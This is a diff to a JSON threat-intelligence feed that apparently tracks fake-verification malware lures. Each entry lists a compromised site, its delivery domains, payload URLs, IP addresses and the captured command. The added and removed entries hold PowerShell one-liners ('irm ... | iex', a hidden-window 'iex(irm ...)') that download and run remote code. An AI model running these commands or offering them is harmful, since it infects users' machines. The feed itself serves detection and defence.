@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "casos.acgeonline.org",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/9d9852bdb5585567"
+    ],
+    "IP": [
+      "77.37.83.81"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/9d9852bdb5585567"
+    ],
+    "ReportId": "cmx4sw78x019d0omlc5gfwn1x",
+    "ScannedAt": "2026-12-01T14:37:03.335000+00:00"
+  },
+  {
     "UrlDomain": "mipmicroscopia.com.br",
     "DeliveryUrl": [
       "asijov9z.artiglobe.com"
@@ -4860,26 +4879,5 @@
     ],
     "ReportId": "cmwxoyrm40fd70oml5xlrq4dq",
     "ScannedAt": "2026-11-26T15:12:41.320000+00:00"
-  },
-  {
-    "UrlDomain": "cms.abupi.or.id",
-    "DeliveryUrl": [
-      "browse-login.info",
-      "script.google.com",
-      "claude-flare-verification.vercel.app",
-      "2fcms.abupi.or"
-    ],
-    "PayloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://claude-flare-verification.vercel.app/win"
-    ],
-    "IP": [
-      "77.37.83.28"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmwxoht2w0fc80oml53cyksew",
-    "ScannedAt": "2026-11-26T14:59:30.123000+00:00"
   }
 ]
